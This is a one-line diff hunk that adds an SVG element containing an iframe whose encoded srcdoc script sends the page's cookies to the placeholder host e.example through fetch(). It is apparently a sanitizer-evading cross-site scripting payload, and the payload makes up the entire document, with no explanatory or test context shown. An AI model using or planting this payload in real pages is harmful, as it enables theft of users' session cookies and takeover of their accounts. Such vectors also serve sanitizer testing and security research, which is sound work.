@@ -1,0 +1,1 @@
+<svg viewBox="0 0 1 1"><p></p><iframe srcdoc="&lt;script&gt;fetch(`//e.example/`+document.cookie)&lt;/script&gt;"></iframe></svg>
